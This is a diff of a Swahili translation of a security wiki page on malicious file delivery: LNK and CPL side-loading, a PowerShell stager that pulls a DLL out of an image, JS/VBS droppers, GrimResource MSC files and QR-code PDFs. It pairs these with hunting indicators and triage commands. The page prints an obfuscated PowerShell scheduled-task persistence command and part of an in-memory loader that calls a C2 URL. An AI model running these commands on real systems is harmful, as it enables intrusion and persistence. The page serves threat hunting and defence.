+5. Uendelevu huwekwa kwa **kazi iliyoratibiwa ya kila dakika** inayoanzisha programu pangishi inayoaminika kutoka kwenye njia inayoweza kuandikwa na mtumiaji.
 
-Dalili chache za kutafuta katika muundo huu:
+Vidokezo vichache vya kutafuta kutokana na muundo huu:
 
 ```powershell
 # Suspicious split-token PowerShell seen in LNK chains
@@ -274,25 +274,25 @@ r''e''n
 &(g''cm sch*) /create /Sc minute /tn GoogleErrorReport /tr "$env:PUBLIC\Fondue"
 ```
 
-Muundo muhimu wa staging wa kutambua ni:
+Muundo muhimu wa uwekaji wa faili za awali wa kutambua ni:
 - `C:\Users\Public\<decoy>.pdf`
 - `C:\Users\Public\<trusted>.exe`
 - `C:\Users\Public\<malicious>.cpl` au `.dll`
 - `C:\Windows\Tasks\<blob>.dat`
 
-### Kwa nini hatua ya pili ni fiche
+### <span class="translation-source-anchor" id="why-the-second-stage-is-stealthy"></span>Kwa nini hatua ya pili ni fiche
 
-Katika uchunguzi wa Rapid7, scheduled task ilizindua **`Fondue.exe`** mara kwa mara kutoka `C:\Users\Public\`. Kwa kuwa **`APPWIZ.cpl`** iliwekwa pamoja nayo na kusafirisha **`RunFODW`**, binary ya Microsoft inayoaminika ilipakia CPL ya mshambuliaji badala ya nakala halali ya mfumo.
+Katika uchunguzi kifani wa Rapid7, kazi iliyoratibiwa ilizindua mara kwa mara **`Fondue.exe`** kutoka `C:\Users\Public\`. Kwa sababu **`APPWIZ.cpl`** iliwekwa kando yake na kusafirisha **`RunFODW`**, programu pangishi ya Microsoft inayoaminika ilipakia CPL ya mshambulizi badala ya nakala halali ya mfumo.
 
-Kisha CPL:
-- Husoma blob ya **AES-256-CBC** kutoka `C:\Windows\Tasks\editor.dat`
-- Huifungua kwa kutumia **Windows CNG / `bcrypt.dll`**
-- Hutenga memory inayoweza kutekelezeka na kunakili shellcode iliyofunguliwa humo
-- Huitekeleza kwa njia isiyo ya moja kwa moja kwa kupitisha pointer ya shellcode kama callback ya **`EnumUILanguagesW`**
+Kisha CPL hufanya yafuatayo:
+- Husoma kipande cha data cha **AES-256-CBC** kutoka `C:\Windows\Tasks\editor.dat`
+- Hukisimbua kupitia **Windows CNG / `bcrypt.dll`**
+- Hutenga kumbukumbu inayoweza kutekelezeka na kunakili shellcode iliyosimbuliwa
+- Huitekeleza kwa njia isiyo ya moja kwa moja kwa kupitisha kielekezi cha shellcode kama callback ya **`EnumUILanguagesW`**
 
-Hatua hiyo ya mwisho inafaa kutafutwa kivyake: malware mara nyingi huepuka kuruka moja kwa moja kwa `((void(*)())buf)()` na badala yake hutumia vibaya **WinAPI halali inayopokea callback** kuhamisha utekelezaji.
+Hatua hiyo ya mwisho inafaa kutafutiwa kando: programu hasidi mara nyingi huepuka kuruka moja kwa moja kwa `((void(*)())buf)()` na badala yake hutumia vibaya **WinAPI halali inayopokea callback** kuhamisha utekelezaji.
 
-Payload iliyofunguliwa katika kampeni hii ilikuwa shellcode ya **Donut**, ambayo kisha ilipakia PE ya mwisho kikamilifu kwenye memory na kurekebisha **AMSI/WLDP/ETW** katika process ya sasa kabla ya kukabidhi utekelezaji. Kwa maelezo zaidi kuhusu side-loading na uchakataji wa baada ya utekelezaji unaokaa kwenye memory, tazama:
+Payload iliyosimbuliwa katika kampeni hii ilikuwa shellcode ya **Donut** , ambayo kisha ilipanga PE ya mwisho kikamilifu kwenye kumbukumbu na kurekebisha **AMSI/WLDP/ETW** katika mchakato wa sasa kabla ya kukabidhi utekelezaji. Kwa maelezo zaidi kuhusu upakiaji wa pembeni na uchakataji wa baada ya utekelezaji ulio kwenye kumbukumbu, tazama:
 
 {{#ref}}
 ../../windows-hardening/windows-local-privilege-escalation/dll-hijacking/README.md
@@ -302,30 +302,30 @@ Payload iliyofunguliwa katika kampeni hii ilikuwa shellcode ya **Donut**, ambayo
 ../../windows-hardening/av-bypass.md
 {{#endref}}
 
-Mikakati ya vitendo ya kutafuta:
-- `.lnk` inayozindua `powershell.exe` au `conhost.exe` ikifuatiwa na hati ya udanganyifu inayoonekana.
-- Upakuaji wa muda mfupi kwenda **`C:\Users\Public\`** ukifuatiwa mara moja na kubadilishwa majina kutoka kwenye viendelezi visivyoeleweka.
-- Scheduled tasks zenye majina yasiyo na mashaka, kama `GoogleErrorReport`, zinazoendesha kutoka **directories zinazoweza kuandikiwa na mtumiaji**.
-- Binaries zinazoaminika zinazopakia faili za **`.cpl` / `.dll`** kutoka kwenye directory ileile isiyo ya mfumo.
-- Blobs za maandishi ya Base64 zilizoandikwa chini ya **`C:\Windows\Tasks\`** kisha kusomwa na module iliyopakiwa kwa side-loading.
+Njia za vitendo za kuanza uchunguzi:
+- `.lnk` ikizindua `powershell.exe` au `conhost.exe`, ikifuatiwa na hati ya udanganyifu inayoonekana.
+- Vipakuliwa vya muda mfupi kwenda **`C:\Users\Public\`** vikifuatiwa na kubadilishwa majina mara moja kutoka viendelezi visivyo na maana.
+- Kazi zilizoratibiwa zenye majina ya kawaida kama `GoogleErrorReport` zinazoendeshwa kutoka **saraka zinazoweza kuandikwa na mtumiaji**.
+- Programu zinazoaminika zinazopakia faili za **`.cpl` / `.dll`** kutoka saraka ileile isiyo ya mfumo.
+- Vipande vya maandishi vya Base64 vilivyoandikwa chini ya **`C:\Windows\Tasks\`** na kisha kusomwa na moduli iliyopakiwa pembeni.
 
-## Payloads zilizotenganishwa kwa alama za steganography kwenye picha (PowerShell stager)
+## <span class="translation-source-anchor" id="steganography-delimited-payloads-in-images-powershell-stager"></span>Payload zilizofichwa kwa steganografia ndani ya picha na kutenganishwa kwa alama (PowerShell stager)
 
-Minyororo ya loader ya hivi karibuni husambaza JavaScript/VBS iliyofichwa ambayo husimbua na kuendesha PowerShell stager ya Base64. Stager hiyo hupakua picha (mara nyingi GIF) iliyo na .NET DLL iliyosimbwa kwa Base64 na kufichwa kama maandishi ya kawaida kati ya alama za kipekee za mwanzo/mwisho. Script hutafuta alama hizi za utenganishaji (mifano iliyoonekana kwenye mazingira halisi: «<<sudo_png>> … <<sudo_odt>>>»), hutoa maandishi yaliyo kati yake, huyasimbua kutoka Base64 kuwa bytes, hupakia assembly kwenye memory na kuita entry method inayojulikana kwa URL ya C2.<sup>[[5]](#references)</sup>
+Minyororo ya hivi karibuni ya vipakiaji huwasilisha JavaScript/VBS iliyofichwa ambayo husimbua na kuendesha PowerShell stager ya Base64. Stager hiyo hupakua picha (mara nyingi GIF) iliyo na DLL ya .NET iliyosimbwa kwa Base64 na kufichwa kama maandishi ya kawaida kati ya alama za kipekee za mwanzo/mwisho. Hati hutafuta vitenganishi hivi (mifano iliyoonekana: «<<sudo_png>> … <<sudo_odt>>>»), huchopoa maandishi yaliyo katikati, huyasimbua kutoka Base64 hadi baiti, hupakia mkusanyiko kwenye kumbukumbu na kuita mbinu inayojulikana ya kuingilia kwa kutumia URL ya C2.<sup>[[5]](#references)</sup>
 
 Mtiririko wa kazi
-- Hatua ya 1: Archived JS/VBS dropper → husimbua Base64 iliyopachikwa → huzindua PowerShell stager kwa kutumia -nop -w hidden -ep bypass.
-- Hatua ya 2: PowerShell stager → hupakua picha, huchonga Base64 iliyotenganishwa kwa alama, hupakia .NET DLL kwenye memory na kuita method yake (kwa mfano, VAI) ikipitisha URL ya C2 na options.
-- Hatua ya 3: Loader hupata payload ya mwisho na kwa kawaida huiingiza kupitia process hollowing ndani ya binary inayoaminika (mara nyingi MSBuild.exe).<sup>[[7]](#references)[[8]](#references)</sup> Tazama maelezo zaidi kuhusu process hollowing na utekelezaji wa proxy kupitia utility zinazoaminika hapa:
+- Hatua ya 1: Kitelekezaji cha JS/VBS kilichowekwa kwenye kumbukumbu ya faili → hufungua Base64 iliyopachikwa → huzindua kiandaaji cha PowerShell kwa -nop -w hidden -ep bypass.
+- Hatua ya 2: Kiandaaji cha PowerShell → hupakua picha, huchopoa Base64 iliyowekewa alama za mipaka, hupakia DLL ya .NET kwenye kumbukumbu na kuita mbinu yake (kwa mfano, VAI) ikipitisha URL ya C2 na chaguo.
+- Hatua ya 3: Kipakiaji hurejesha mzigo wa mwisho na kwa kawaida huuingiza kupitia ubandikaji wa mchakato ndani ya programu ya mfumo inayoaminika (mara nyingi MSBuild.exe).<sup>[[7]](#references)[[8]](#references)</sup> Tazama maelezo zaidi kuhusu ubandikaji wa mchakato na utekelezaji wa proksi kupitia zana za mfumo zinazoaminika hapa:
 
 {{#ref}}
 ../../reversing/common-api-used-in-malware.md
 {{#endref}}
 
-Mfano wa PowerShell wa kuchonga DLL kutoka kwenye picha na kuita .NET method kwenye memory:
+Mfano wa PowerShell wa kuchopoa DLL kutoka kwenye picha na kuita mbinu ya .NET ndani ya kumbukumbu:
 
 <details>
-<summary>Kichimbua na loader wa PowerShell wa stego payload</summary>
+<summary>Kichopoa na kipakiaji cha mzigo wa steganografia wa PowerShell</summary>
 
 ```powershell
 # Download the carrier image and extract a Base64 DLL between custom markers, then load and invoke it in-memory
@@ -352,35 +352,35 @@ $null = $method.Invoke($null, @($C2, $env:PROCESSOR_ARCHITECTURE))
 </details>
 
 Vidokezo
-- Hii ni ATT&CK T1027.003 (steganography/marker-hiding).<sup>[[6]](#references)</sup> Alama hutofautiana kati ya kampeni.
-- Uwekaji kando wa AMSI/ETW na uondoaji wa obfuscation ya string hutumika kwa kawaida kabla ya kupakia assembly.
-- Uwindaji: changanua picha zilizopakuliwa kutafuta delimiters zinazojulikana; tambua PowerShell inayofikia picha na mara moja ku-decode blob za Base64.
+- Hii ni ATT&CK T1027.003 (steganografia/ufichaji wa alama).<sup>[[6]](#references)</sup> Alama hutofautiana kati ya kampeni.
+- Ukwepaji wa AMSI/ETW na ufichuaji wa misimbo ya nyuzi hutumika kwa kawaida kabla ya kupakia mkusanyiko.
+- Uwindaji: changanua picha zilizopakuliwa kutafuta vitenganishi vinavyojulikana; tambua PowerShell inayofikia picha na kusimbua mara moja vifurushi vya Base64.
 
-Tazama pia zana za stego na mbinu za carving:
+Tazama pia zana za steganografia na mbinu za kuchopoa:
 
 {{#ref}}
 ../../stego/workflow/README.md#quick-triage-checklist-first-10-minutes
 {{#endref}}
 
-## JS/VBS droppers → hatua ya maandalizi ya PowerShell kupitia Base64
+## <span class="translation-source-anchor" id="jsvbs-droppers--base64-powershell-staging"></span>Vitelekezaji vya JS/VBS → uwekaji wa hatua ya PowerShell kupitia Base64
 
-Hatua ya mwanzo inayojirudia ni faili ndogo ya `.js` au `.vbs` iliyofichwa sana, inayowasilishwa ndani ya archive. Lengo lake pekee ni ku-decode string ya Base64 iliyopachikwa na kuzindua PowerShell kwa `-nop -w hidden -ep bypass` ili kuanzisha hatua inayofuata kupitia HTTPS.<sup>[[5]](#references)</sup>
+Hatua ya mwanzo inayojirudia ni faili ndogo ya `.js` au `.vbs` iliyofichwa kwa kiwango kikubwa, inayowasilishwa ndani ya kumbukumbu ya faili. Lengo lake pekee ni kusimbua mfuatano wa Base64 uliopachikwa na kuzindua PowerShell kwa `-nop -w hidden -ep bypass` ili kuanzisha hatua inayofuata kupitia HTTPS.<sup>[[5]](#references)</sup>
 
-Mantiki ya msingi (muhtasari):
-- Soma yaliyomo kwenye faili yenyewe
-- Tafuta blob ya Base64 iliyo kati ya string za upotoshaji
-- Decode iwe PowerShell ya ASCII
-- Tekeleza kwa `wscript.exe`/`cscript.exe` inayoanzisha `powershell.exe`
+Mantiki ya kielelezo (ya kufikirika):
+- Soma yaliyomo kwenye faili lenyewe
+- Tafuta blobu ya Base64 kati ya mifuatano ya upotoshaji
+- Simbua hadi maandishi ya PowerShell ya ASCII
+- Tekeleza kwa kutumia `wscript.exe`/`cscript.exe` kuita `powershell.exe`
 
 Viashiria vya uwindaji
-- Viambatisho vya JS/VBS vilivyo kwenye archive vinavyoanzisha `powershell.exe` chenye `-enc`/`FromBase64String` kwenye mstari wa amri.
-- `wscript.exe` inayoanzisha `powershell.exe -nop -w hidden` kutoka kwenye njia za muda za mtumiaji.
+- Viambatisho vya JS/VBS vilivyohifadhiwa kwenye kumbukumbu vikizindua `powershell.exe` na `-enc`/`FromBase64String` kwenye mstari wa amri.
+- `wscript.exe` ikizindua `powershell.exe -nop -w hidden` kutoka kwenye njia za muda za mtumiaji.
 
-## Nyaraka za MSC kama vyombo vya utekelezaji (GrimResource)
+## <span class="translation-source-anchor" id="msc-documents-as-execution-containers-grimresource"></span>Hati za MSC kama vyombo vya utekelezaji (GrimResource)
 
-Faili za Microsoft Management Console (`.msc`) ni ufafanuzi wa console wa XML ambao kwa kawaida hufunguliwa na `mmc.exe`. **GrimResource** hutumia vibaya rejeleo la `StringTable` kwa resource ya `apds.dll` iliyo na primitive ya zamani ya XSS, hivyo mtumiaji anapofungua console iliyotengenezwa, JavaScript huendeshwa ndani ya `mmc.exe`. Sampuli zilizoonekana ziliunganisha obfuscation inayotegemea `transformNode` na **DotNetToJScript** ili kuanzisha payload ya .NET bila kutumia njia ya kawaida ya Office-macro.<sup>[[9]](#references)</sup>
+Faili za Microsoft Management Console (`.msc`) ni ufafanuzi wa konsoli wa XML ambao kwa kawaida hufunguliwa na `mmc.exe`. **GrimResource** hutumia kwa nia ovu rejeleo la `StringTable` kwa rasilimali ya `apds.dll` iliyo na mbinu ya zamani ya XSS, hivyo mtumiaji anapofungua konsoli iliyoundwa mahsusi, JavaScript huendeshwa ndani ya `mmc.exe`. Sampuli zilizochunguzwa zilichanganya ufichaji unaotumia `transformNode` na **DotNetToJScript** ili kuanzisha payload ya .NET bila kutumia njia ya kawaida ya makro za Office.<sup>[[9]](#references)</sup>
 
-Kwa uchunguzi wa awali tuli, ichukulie MSC isiyoaminika kama maandishi na **usiibofye mara mbili**:<sup>[[9]](#references)</sup>
+Kwa uchunguzi wa awali tuli, ichukulie MSC isiyoaminika kama maandishi na **usiibofye mara mbili** :<sup>[[9]](#references)</sup>
 
 ```bash
 file lure.msc
@@ -389,13 +389,13 @@ grep -Eina 'apds\.dll|res://|StringTable|transformNode|ActiveXObject|FromBase64S
 strings -el lure.msc | grep -Ei 'powershell|cmd\.exe|http|base64'
 ```
 
-Mabadiliko muhimu ya kuchunguza wakati wa utekelezaji ni `mmc.exe` kupakia CLR au vijenzi vya script, kuanzisha miunganisho ya mtandao, au kuwasha `powershell.exe`, `cmd.exe`, `wscript.exe`, `cscript.exe`, `mshta.exe`, `rundll32.exe`, au faili ya programu isiyotarajiwa. Umbizo hili ni halali, kwa hiyo ugunduzi unapaswa kuoanisha **chanzo + maudhui ya XML/script yanayotia shaka + tabia ya `mmc.exe`** badala ya kuzuia kila MSC.<sup>[[9]](#references)</sup>
+Viashiria muhimu vya uchunguzi wakati wa utekelezaji ni `mmc.exe` kupakia CLR au vipengele vya hati, kuanzisha miunganisho ya mtandao, au kuanzisha `powershell.exe`, `cmd.exe`, `wscript.exe`, `cscript.exe`, `mshta.exe`, `rundll32.exe`, au faili inayotekelezeka isiyotarajiwa. Muundo huu ni halali, kwa hivyo ugunduzi unapaswa kuoanisha **chanzo + maudhui ya XML/hati yenye shaka + tabia ya `mmc.exe`** badala ya kuzuia kila MSC.<sup>[[9]](#references)</sup>
 
-## PDF/QR zinazoelekeza upya na udhibiti wa payload
+## <span class="translation-source-anchor" id="pdfqr-redirectors-and-payload-gating"></span>PDF/QR zinazoelekeza upya na udhibiti wa uwasilishaji wa payload
 
-PDF haihitaji kutumia exploit ili iwe na manufaa. Kampeni za hivi karibuni huweka **msimbo wa QR au kiungo cha kawaida** kwenye hati inayoonekana haina madhara, huhamisha kipindi cha kivinjari mbali na vidhibiti vya barua pepe, na kubinafsisha lengwa kwa kutumia anwani ya mpokeaji. Microsoft ilirekodi mwaka wa 2025 PDF ambazo URL za QR zilikuwa za kipekee kwa kila mpokeaji na kuelekeza kwenye miundombinu ya ukusanyaji wa vitambulisho vya RaccoonO365; msururu mwingine ulitumia udhibiti kulingana na IP/mazingira ili kuwapa wageni waliochaguliwa njia ya JavaScript/MSI, lakini kuwapa vichanganuzi au wateja wasiokubaliwa PDF isiyo na madhara.<sup>[[10]](#references)</sup>
+PDF haihitaji kuwa na udhaifu wa kiusalama ili iwe na manufaa. Kampeni za hivi majuzi huweka **msimbo wa QR au kiungo cha kawaida** kwenye hati inayoonekana kuwa salama, huhamisha kipindi cha kivinjari kutoka kwenye udhibiti wa barua pepe, na kubinafsisha anwani lengwa kwa kutumia anwani ya mpokeaji. Microsoft iliripoti PDF za mwaka 2025 ambazo URL za QR zilikuwa za kipekee kwa kila mpokeaji na kuelekeza kwenye miundombinu ya RaccoonO365 ya kuiba vitambulisho; msururu sambamba ulitumia udhibiti kulingana na IP/mazingira ili kuwasilisha mfuatano wa JavaScript/MSI kwa wageni waliochaguliwa, lakini PDF isiyo na madhara kwa vichanganuzi au wateja wasiokubalika.<sup>[[10]](#references)</sup>
 
-Chunguza vitendo vya PDF na misimbo ya QR inayoonyeshwa. Msimbo wa QR unaweza kuchorwa kama vekta badala ya kuhifadhiwa kama picha inayoweza kutolewa, kwa hiyo geuza kila ukurasa kuwa picha za raster na pia utoe picha zilizopachikwa:
+Chunguza vitendo vyote vya PDF pamoja na misimbo ya QR inayoonyeshwa. QR inaweza kuchorwa kwa vekta badala ya kuhifadhiwa kama picha inayoweza kutolewa, kwa hiyo badilisha kila ukurasa kuwa picha na pia utoe picha zilizopachikwa:
 
 ```bash
 pdfid.py lure.pdf
@@ -407,11 +407,11 @@ pdftoppm -png -r 300 lure.pdf page
 zbarimg --quiet image-*.png page-*.png
 ```
 
-Kagua destination zilizofichuliwa na redirects kutoka kwenye mfumo wa uchanganuzi uliotengwa, bila kuingia katika akaunti. Vipengele muhimu vya kutafuta ni PDF zenye QR pekee na ujumbe wa barua pepe ulio karibu tupu, anwani ya barua pepe ya mpokeaji iliyowekwa ndani ya query parameter, redirects kadhaa kupitia huduma za hosting zinazoaminika, na maudhui tofauti kulingana na IP, eneo la kijiografia, cookies, referrer au user agent. Linganisha maombi kwa kutumia profiles zilizodhibitiwa, kwa sababu fetch moja ya sandbox inaweza kupokea decoy pekee.<sup>[[10]](#references)</sup>
+Kagua anwani lengwa zilizofasuliwa na uelekezaji upya kutoka kwenye mfumo wa uchanganuzi uliotengwa bila kuingia kwenye akaunti. Vipengele muhimu vya kutafuta ni pamoja na PDF zenye QR pekee na sehemu tupu karibu zote za ujumbe wa barua pepe, anwani ya barua pepe ya mpokeaji iliyopachikwa kwenye kigezo cha hoja, uelekezaji upya kadhaa kupitia huduma za upangishaji zinazoaminika, na maudhui tofauti kulingana na IP, eneo la kijiografia, vidakuzi, kiashiria cha chanzo, au wakala wa mtumiaji. Linganisha maombi kwa kutumia wasifu zilizodhibitiwa kwa kuwa uchukuaji mmoja tu wa sandbox unaweza kupokea chambo.<sup>[[10]](#references)</sup>
 
-## Faili za Windows za kuiba NTLM hashes
+## <span class="translation-source-anchor" id="windows-files-to-steal-ntlm-hashes"></span>Faili za Windows za kuiba heshi za NTLM
 
-Angalia ukurasa kuhusu **maeneo ya kuiba NTLM creds**:
+Angalia ukurasa kuhusu **maeneo ya kuiba vitambulisho vya NTLM**:
 
 {{#ref}}
 ../../windows-hardening/ntlm/places-to-steal-ntlm-creds.md
@@ -422,20 +422,20 @@ Angalia ukurasa kuhusu **maeneo ya kuiba NTLM creds**:
 
 ## <span class="translation-source-anchor" id="references"></span>Marejeleo
 
-- [1] [HTB Job – LibreOffice macro → IIS webshell → GodPotato](https://0xdf.gitlab.io/2026/01/26/htb-job.html)
-- [2] [Check Point Research – Kampeni ya ZipLine: Shambulio la kisasa la phishing linalolenga kampuni za Marekani](https://research.checkpoint.com/2025/zipline-phishing-campaign/)
-- [3] [Rapid7 – Malware à la Mode: Kufuatilia mbinu za Dropping Elephant kupitia mfululizo wa loader wenye mandhari ya China](https://www.rapid7.com/blog/post/tr-malware-tracking-dropping-elephant-tradecraft-china-themed-loader-chain)
-- [4] [Hijack the TypeLib – Mbinu mpya ya COM persistence (CICADA8)](https://cicada-8.medium.com/hijack-the-typelib-new-com-persistence-technique-32ae1d284661)
-- [5] [Unit 42 – PhantomVAI Loader inasambaza aina mbalimbali za infostealers](https://unit42.paloaltonetworks.com/phantomvai-loader-delivers-infostealers/)
-- [6] [MITRE ATT&CK – Steganography (T1027.003)](https://attack.mitre.org/techniques/T1027/003/)
-- [7] [MITRE ATT&CK – Process Hollowing (T1055.012)](https://attack.mitre.org/techniques/T1055/012/)
-- [8] [MITRE ATT&CK – Utekelezaji kupitia proxy ya zana za msanidi zinazoaminika: MSBuild (T1127.001)](https://attack.mitre.org/techniques/T1127/001/)
-- [9] [Elastic Security Labs – GrimResource: Microsoft Management Console kwa ufikiaji wa awali na ukwepaji](https://www.elastic.co/security-labs/threat-command/grimresource)
-- [10] [Microsoft Security Blog – Wahusika tishio wanatumia msimu wa kodi kuendesha kampeni za phishing zenye mandhari ya kodi](https://www.microsoft.com/en-us/security/blog/2025/04/03/threat-actors-leverage-tax-season-to-deploy-tax-themed-phishing-campaigns/)
-- [11] [Cisco Talos – Mlolongo wa usambazaji wa UAT-11587 na backdoor ya Antino](https://blog.talosintelligence.com/china-nexus-uat-11587-targets-government-and-policy-organizations-across-asia-with-antino-backdoor/)
-- [12] [FortiGuard Labs - BITTER Inaongeza PapRAT kwenye Silaha Zake](https://www.fortinet.com/blog/threat-research/bitter-expands-its-arsenal-with-paprat)
-- [13] [Microsoft Learn - Amri ya ftp](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/ftp)
+- [1] [HTB Job – Makro ya LibreOffice → webshell ya IIS → GodPotato](https://0xdf.gitlab.io/2026/01/26/htb-job.html)
+- [2] [Check Point Research – Kampeni ya ZipLine: Shambulio tata la hadaa linalolenga kampuni za Marekani](https://research.checkpoint.com/2025/zipline-phishing-campaign/)
+- [3] [Rapid7 – Programu hasidi kwa Mtindo: Kufuatilia mbinu za Dropping Elephant kupitia msururu wa vipakiaji wenye mandhari ya China](https://www.rapid7.com/blog/post/tr-malware-tracking-dropping-elephant-tradecraft-china-themed-loader-chain)
+- [4] [Tekeleza utekaji wa TypeLib – Mbinu mpya ya kudumu ya COM (CICADA8)](https://cicada-8.medium.com/hijack-the-typelib-new-com-persistence-technique-32ae1d284661)
+- [5] [Unit 42 – Kipakiaji cha PhantomVAI husambaza aina mbalimbali za programu za kuiba taarifa](https://unit42.paloaltonetworks.com/phantomvai-loader-delivers-infostealers/)
+- [6] [MITRE ATT&CK – Steganografia (T1027.003)](https://attack.mitre.org/techniques/T1027/003/)
+- [7] [MITRE ATT&CK – Kuficha maudhui ya mchakato (T1055.012)](https://attack.mitre.org/techniques/T1055/012/)
+- [8] [MITRE ATT&CK – Utekelezaji kupitia programu za msanidi zinazoaminika: MSBuild (T1127.001)](https://attack.mitre.org/techniques/T1127/001/)
+- [9] [Elastic Security Labs – GrimResource: Microsoft Management Console kwa ufikiaji wa awali na kukwepa ugunduzi](https://www.elastic.co/security-labs/threat-command/grimresource)
+- [10] [Blogu ya Usalama ya Microsoft – Watendaji tishio hutumia msimu wa kodi kuendesha kampeni za hadaa zenye mada ya kodi](https://www.microsoft.com/en-us/security/blog/2025/04/03/threat-actors-leverage-tax-season-to-deploy-tax-themed-phishing-campaigns/)
+- [11] [Cisco Talos – Mlolongo wa uwasilishaji wa UAT-11587 na mlango wa nyuma wa Antino](https://blog.talosintelligence.com/china-nexus-uat-11587-targets-government-and-policy-organizations-across-asia-with-antino-backdoor/)
+- [12] [FortiGuard Labs - BITTER Yapanua Silaha Zake kwa PapRAT](https://www.fortinet.com/blog/threat-research/bitter-expands-its-arsenal-with-paprat)
+- [13] [Microsoft Learn - amri ya ftp](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/ftp)
 - [14] [LOLBAS - Ftp.exe](https://lolbas-project.github.io/lolbas/Binaries/Ftp/)
-- [15] [Microsoft Learn - Aina ya Custom Action 2](https://learn.microsoft.com/en-us/windows/win32/msi/custom-action-type-2)
-- [16] [Microsoft Learn - Chaguo za uchakataji wa matokeo ya Custom Action](https://learn.microsoft.com/en-us/windows/win32/msi/custom-action-return-processing-options)
+- [15] [Microsoft Learn - Aina ya Kitendo Maalum 2](https://learn.microsoft.com/en-us/windows/win32/msi/custom-action-type-2)
+- [16] [Microsoft Learn - Chaguo za Kuchakata Matokeo ya Kitendo Maalum](https://learn.microsoft.com/en-us/windows/win32/msi/custom-action-return-processing-options)
 {{#include ../../banners/hacktricks-training.md}}
